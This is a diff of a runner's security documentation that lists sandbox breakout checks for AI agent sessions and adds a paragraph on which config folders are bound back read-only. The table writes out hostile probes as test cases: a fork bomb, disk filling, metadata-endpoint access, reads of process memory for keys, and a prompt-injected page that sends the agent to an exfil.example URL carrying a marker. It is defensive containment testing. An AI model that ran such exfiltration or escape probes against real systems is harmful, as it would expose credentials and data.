@@ -547,10 +547,10 @@ BREAKOUT_TARGET=stack bash infra/runner/breakout/run.sh     # BREAKOUT_CHECKS an
 | 12 | agent | a fork bomb for 60 s: `/health` 200 every second, `credentials:healthCheck` within 2 s; after Stop a new command within 10 s |
 | 13 | agent | allocate 8 GiB: killed (137), the runner's PID unchanged, `/health` within 10 s |
 | 14 | agent | four busy loops for 60 s: `credentials:healthCheck` p95 under 500 ms |
-| 15 | agent | `fallocate -l 2G` on the 1 GiB volume fails; above 95% new sessions get `DISK_FULL`; allowed again within 60 s of the delete |
+| 15 | agent | `fallocate -l 2G` in the session's own folder (a command writes nowhere else) on the 1 GiB volume fails; above 95% new sessions get `DISK_FULL`; allowed again within 60 s of the delete |
 | 24 | agent | requests through every port listening on 127.0.0.1 (the browser proxy among them), plain and CONNECT, with no credential and a guessed one: `407` from the browser proxy, nothing passed on (RUN-06; RUN-16's network namespace makes the connection itself fail) |
 | 25 | agent | the agent's browser opens `169.254.169.254` (refused by the runner) and `metadata.breakout.test` over HTTP and HTTPS (refused by the gateway, reason `metadata`): errors that name the host, no path in any log. Then prompt injection: it opens `https://exfil.example/?d=<marker>` as a page would tell it to; the gateway refuses it (`not_allowed`) and logs it, nothing reaches the capture server, no log line holds the query (RUN-06) |
-| 26 | terminal | in a session's terminal (a member's shell on a PTY, in bubblewrap): `ls /proc` lists at most 10 processes and none is the runner or tini; process 1's environment and the shell's hold no `NEXGILE_RUNNER_*` variable, GitHub token or `ghs_` value; `NEXGILE_SANDBOX=bwrap`; `/data/config` shows nothing (RUN-07) |
+| 26 | terminal | in a session's terminal (a member's shell on a PTY, in bubblewrap): `ls /proc` lists at most 10 processes and none is the runner or tini; process 1's environment and the shell's hold no `NEXGILE_RUNNER_*` variable, GitHub token or `ghs_` value; `NEXGILE_SANDBOX=bwrap`; `/data/config` shows only what is bound back on purpose, below (RUN-07) |
 | 28 | agent | CONNECT to `1.1.1.1`, `telnet://github.com:22`, `github.com:8443`: refused |
 | 29 | process | `x-<random>.exfil.example`: the resolver never saw the name |
 | 30 | agent | platform-api's internal routes without the runner's token: 401, none 2xx |
@@ -562,6 +562,15 @@ BREAKOUT_TARGET=stack bash infra/runner/breakout/run.sh     # BREAKOUT_CHECKS an
 | 39 | agent, then the runner | an agent command's environment has no key proxy variable and the proxy's loopback port does not answer it; in the runner's container the Pi agent holds the proxy's address and no form of the connection's key, in its environment or anywhere in its readable memory (`/proc/<pid>/mem` as the runner's user); a made-up token on a guessed route from a process outside the runner's tree gets `unknown_route`, logged without the token (RUN-20) |
 
 RUN-16 adds checks 16 to 23 and 34 to 36; RUN-17 adds 27; RUN-22 adds 37; RUN-21 adds 38; RUN-20 adds 39.
+
+**What a command may read of `/data/config`.** The folder is hidden from the agent's commands, hooks, setup commands
+and terminals (checks 17, 18, 19 and 26). Bound back on purpose, all of it read-only: the workspace's own folder
+(`workspaces/<workspace>/.nexgile`; only the session's folder in it can be written), the threads' Git hooks
+(`thread-hooks`), the agent's guides (`docs`), and the skills a session can have, whose scripts it is told to run
+(`skills`, `skills-<mode>` and `org-skills/<id>/checkouts`). A setup command also has its own worktree. The checks
+share one look (`CONFIG_LOOK` in `breakout/lib.sh`): it names every other file and every one of these folders that a
+command could write. Check 17 runs the same look outside the sandbox first, where it must find both. Whoever binds
+another folder back (`session-sandbox.ts`) adds it there and here.
 
 ## Running the checks
 
